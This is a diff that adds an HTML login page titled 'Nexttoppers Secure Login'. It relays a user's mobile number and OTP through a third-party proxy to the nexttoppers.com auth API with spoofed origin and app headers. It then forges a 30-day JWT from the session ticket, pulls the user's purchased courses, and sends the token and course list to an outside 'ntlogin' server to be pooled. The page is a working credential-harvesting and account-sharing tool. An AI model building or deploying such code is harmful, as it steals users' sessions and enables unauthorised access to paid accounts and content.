@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nexttoppers Secure Login</title>
+    <!-- Load CryptoJS for HMAC-SHA256 signature generation -->
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.1.1/crypto-js.min.js"></script>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #f3f4f6; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-card { background: #fff; padding: 30px; border-radius: 12px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); width: 100%; max-width: 400px; text-align: center; }
+        h3 { margin-top: 0; color: #1f2937; font-weight: 800; }
+        input { width: 100%; padding: 12px; margin-bottom: 15px; border: 1px solid #d1d5db; border-radius: 8px; box-sizing: border-box; font-size: 16px; outline: none; text-align: center; letter-spacing: 2px; }
+        input:focus { border-color: #2563eb; }
+        button { width: 100%; padding: 14px; background: #2563eb; color: #fff; border: none; border-radius: 8px; font-weight: bold; font-size: 16px; cursor: pointer; transition: 0.2s; }
+        button:hover { background: #1d4ed8; }
+        button:disabled { background: #94a3b8; cursor: not-allowed; }
+        .status { margin-top: 15px; font-size: 0.9rem; font-weight: 600; color: #4b5563; }
+        .error { color: #ef4444; }
+        .success { color: #10b981; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="login-card">
+    <h3>System Login</h3>
+    
+    <!-- Step 1: Mobile -->
+    <div id="step-mobile">
+        <p style="color: #6b7280; font-size: 0.9rem;">Enter registered mobile number</p>
+        <input type="tel" id="mobile" placeholder="Mobile Number" maxlength="10">
+        <button id="btn-send-otp" onclick="sendOtp()">Get OTP</button>
+    </div>
+
+    <!-- Step 2: OTP -->
+    <div id="step-otp" class="hidden">
+        <p style="color: #6b7280; font-size: 0.9rem;">Enter OTP sent to <span id="display-mob" style="font-weight:bold; color:#1f2937;"></span></p>
+        <input type="text" id="otp" placeholder="Enter OTP" maxlength="6">
+        <button id="btn-verify" onclick="verifyOtp()">Verify & Sync</button>
+    </div>
+
+    <div id="status-msg" class="status"></div>
+</div>
+
+<script>
+    // 🔥 ROUTING ARCHITECTURE
+    const NT_PROXY_URL = "https://ntproxy.studyparcham.in/api/v1/proxy";
+    const NT_LOGIN_KV_URL = "https://ntlogin.studyparcham.in";
+    
+    const APP_ID = "1770981347";
+
+    function generateUUID() {
+        if (typeof crypto !== 'undefined' && typeof crypto.randomUUID === 'function') {
+            return crypto.randomUUID();
+        }
+        return 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, function(c) {
+            var r = Math.random() * 16 | 0, v = c == 'x' ? r : (r & 0x3 | 0x8);
+            return v.toString(16);
+        });
+    }
+
+    const deviceId = generateUUID();
+    let currentMobile = "";
+
+    function setStatus(msg, type = "normal") {
+        const el = document.getElementById("status-msg");
+        el.innerText = msg;
+        el.className = `status ${type}`;
+    }
+
+    // --- STEP 1: REQUEST OTP VIA PROXY ---
+    async function sendOtp() {
+        const mobile = document.getElementById("mobile").value.trim();
+        if (mobile.length !== 10) return setStatus("Enter a valid 10-digit number", "error");
+
+        currentMobile = mobile;
+        document.getElementById("btn-send-otp").disabled = true;
+        setStatus("Requesting OTP...");
+
+        const proxyPayload = {
+            target_url: "https://nexttoppers.com/api/service-proxy/auth/auth/check-user",
+            method: "POST",
+            headers: {
+                "accept": "application/json, text/plain, */*",
+                "app_id": APP_ID,
+                "content-type": "application/json",
+                "origin": "https://nexttoppers.com",
+                "platform": "3",
+                "referer": "https://nexttoppers.com/",
+                "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+                "version": "1",
+                "extra_value": "NEXT400",
+                "x-app-id": APP_ID,
+                "x-extra-value": "NEXT400"
+            },
+            payload: {
+                mobile: mobile,
+                device_id: deviceId,
+                is_sms: "1",
+                mobile_otp_login: 1,
+                otp: ""
+            }
+        };
+
+        try {
+            const res = await fetch(NT_PROXY_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(proxyPayload)
+            });
+            const data = await res.json();
+
+            if (data.success || data.responseCode === 2003) {
+                document.getElementById("step-mobile").classList.add("hidden");
+                document.getElementById("step-otp").classList.remove("hidden");
+                document.getElementById("display-mob").innerText = mobile;
+                setStatus("OTP Sent successfully", "success");
+            } else {
+                setStatus(data.message || "Failed to send OTP", "error");
+                document.getElementById("btn-send-otp").disabled = false;
+            }
+        } catch (e) {
+            console.error(e);
+            setStatus("Network error.", "error");
+            document.getElementById("btn-send-otp").disabled = false;
+        }
+    }
+
+    // --- STEP 2: VERIFY OTP VIA PROXY ---
+    async function verifyOtp() {
+        const otp = document.getElementById("otp").value.trim();
+        if (!otp) return setStatus("Enter OTP", "error");
+
+        document.getElementById("btn-verify").disabled = true;
+        setStatus("Verifying OTP...");
+
+        const proxyPayload = {
+            target_url: "https://nexttoppers.com/api/service-proxy/auth/auth/verify-otp",
+            method: "POST",
+            headers: {
+                "accept": "application/json, text/plain, */*",
+                "app_id": APP_ID,
+                "content-type": "application/json",
+                "origin": "https://nexttoppers.com",
+                "platform": "3",
+                "referer": "https://nexttoppers.com/",
+                "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+                "version": "1",
+                "extra_value": "NEXT400",
+                "x-app-id": APP_ID,
+                "x-extra-value": "NEXT400"
+            },
+            payload: {
+                mobile: currentMobile,
+                otp: otp,
+                signup_needed: "0",
+                device_id: deviceId
+            }
+        };
+
+        try {
+            const res = await fetch(NT_PROXY_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(proxyPayload)
+            });
+            const data = await res.json();
+
+            if (data.success && data.data && data.data.ticket) {
+                setStatus("OTP Verified. Generating Security Token...");
+                const user = data.data;
+                
+                const payload = {
+                    user_id: user.id,
+                    app_id: user.app_id,
+                    device_id: user.device_id,
+                    platform: String(user.device_type),
+                    user_type: user.user_type
+                };
+
+                const jwtToken = generateNativeJWT(payload, user.ticket);
+                await fetchAndValidateOrders(jwtToken, user.id);
+
+            } else {
+                setStatus(data.message || "Invalid OTP", "error");
+                document.getElementById("btn-verify").disabled = false;
+            }
+        } catch (e) {
+            console.error(e);
+            setStatus("Verification failed.", "error");
+            document.getElementById("btn-verify").disabled = false;
+        }
+    }
+
+    // --- STEP 3: NATIVE JWT GENERATOR ---
+    function base64url(source) {
+        let encoded = CryptoJS.enc.Base64.stringify(source);
+        return encoded.replace(/=+$/, '').replace(/\+/g, '-').replace(/\//g, '_');
+    }
+
+    function generateNativeJWT(payloadData, ticketKey) {
+        const now = Math.floor(Date.now() / 1000);
+        payloadData.iat = now;
+        payloadData.exp = now + (30 * 24 * 60 * 60); 
+
+        const header = { alg: "HS256", typ: "JWT" };
+        const encHeader = base64url(CryptoJS.enc.Utf8.parse(JSON.stringify(header)));
+        const encPayload = base64url(CryptoJS.enc.Utf8.parse(JSON.stringify(payloadData)));
+        
+        const tokenString = `${encHeader}.${encPayload}`;
+        const signature = CryptoJS.HmacSHA256(tokenString, ticketKey);
+        const encSignature = base64url(signature);
+
+        return `${tokenString}.${encSignature}`;
+    }
+
+    // --- STEP 4: FETCH ORDERS & SYNC TO KV ---
+    async function fetchAndValidateOrders(token, userId) {
+        setStatus("Checking enrolled batches...");
+
+        // 🔥 THE FIX: Injecting ALL required service-proxy headers for the myorders API
+        const proxyPayload = {
+            target_url: "https://nexttoppers.com/api/service-proxy/course/course/myorders?page=1",
+            method: "GET",
+            headers: {
+                "accept": "application/json, text/plain, */*",
+                "app_id": APP_ID,
+                "authorization": `Bearer ${token}`,
+                "content-type": "application/json",
+                "origin": "https://nexttoppers.com",
+                "platform": "3",
+                "referer": "https://nexttoppers.com/",
+                "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+                "user_id": String(userId),
+                "version": "1",
+                "extra_value": "NEXT400",
+                "x-app-id": APP_ID,
+                "x-user-id": String(userId),
+                "x-extra-value": "NEXT400"
+            },
+            payload: {} // GET requests don't need a payload body
+        };
+
+        try {
+            const res = await fetch(NT_PROXY_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(proxyPayload)
+            });
+            const data = await res.json();
+
+            if (data.success && data.data && data.data.length > 0) {
+                setStatus("Batches found! Syncing to database pool...");
+                
+                const enrolledCourseIds = data.data.map(order => order.item_id);
+
+                // Send the generated token and courses to ntlogin to be saved in Cloudflare KV
+                const saveRes = await fetch(`${NT_LOGIN_KV_URL}/api/save-token`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        user_id: userId,
+                        device_id: deviceId,
+                        token: token,
+                        courses: enrolledCourseIds
+                    })
+                });
+                
+                const saveOutput = await saveRes.json();
+                if (saveOutput.success) {
+                    setStatus(`Success! Appended to ${enrolledCourseIds.length} course pools.`, "success");
+                } else {
+                    setStatus("System Error: Failed to save to database.", "error");
+                }
+            } else {
+                setStatus("No active batches found. Token discarded.", "error");
+            }
+        } catch (e) {
+            console.error(e);
+            setStatus("Failed to fetch order history.", "error");
+        }
+    }
+</script>
+
+</body>
+</html>
